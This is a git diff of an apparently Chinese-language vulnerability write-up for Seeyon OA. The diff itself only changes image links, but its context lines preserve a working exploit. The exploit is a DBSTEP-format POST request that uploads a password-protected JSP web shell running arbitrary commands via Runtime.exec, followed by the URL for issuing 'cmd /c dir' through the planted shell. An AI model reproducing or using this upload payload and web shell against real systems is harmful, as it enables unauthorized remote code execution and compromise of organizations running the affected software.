@@ -22,7 +22,7 @@
 
 出现如下图响应，则可能含有漏洞
 
-![[CleanShot2024-09-21at20.10.29@2x.png]]
+![](images/CleanShot2024-09-21at20.10.29@2x.png)
 使用POST请求发出如下请求包
 ```
 DBSTEP V3.0     355             0               666             DBSTEP=OKMLlKlV
@@ -38,7 +38,7 @@ originalCreateDate=wLSGP4oEzLKAz4=iz=66
 <%@ page language="java" import="java.util.*,java.io.*" pageEncoding="UTF-8"%><%!public static String excuteCmd(String c) {StringBuilder line = new StringBuilder();try {Process pro = Runtime.getRuntime().exec(c);BufferedReader buf = new BufferedReader(new InputStreamReader(pro.getInputStream()));String temp = null;while ((temp = buf.readLine()) != null) {line.append(temp+"\n");}buf.close();} catch (Exception e) {line.append(e.getMessage());}return line.toString();} %><%if("calsee".equals(request.getParameter("pwd"))&&!"".equals(request.getParameter("cmd"))){out.println("
 <pre>"+excuteCmd(request.getParameter("cmd")) + "</pre>");}else{out.println(":-)");}%>>a6e4f045d4b8506bf492ada7e3390d7ce
 ```
-![[CleanShot2024-09-21at20.11.06@2x.png]]
+![](images/CleanShot2024-09-21at20.11.06@2x.png)
 
 出现如图响应则为上传成功,访问
 
@@ -46,4 +46,4 @@ originalCreateDate=wLSGP4oEzLKAz4=iz=66
 /seeyon/testtesta.jsp?pwd=calsee&cmd=cmd+/c+dir
 ```
 
-![[CleanShot2024-09-21at20.11.25@2x.png]]
+![](images/CleanShot2024-09-21at20.11.25@2x.png)
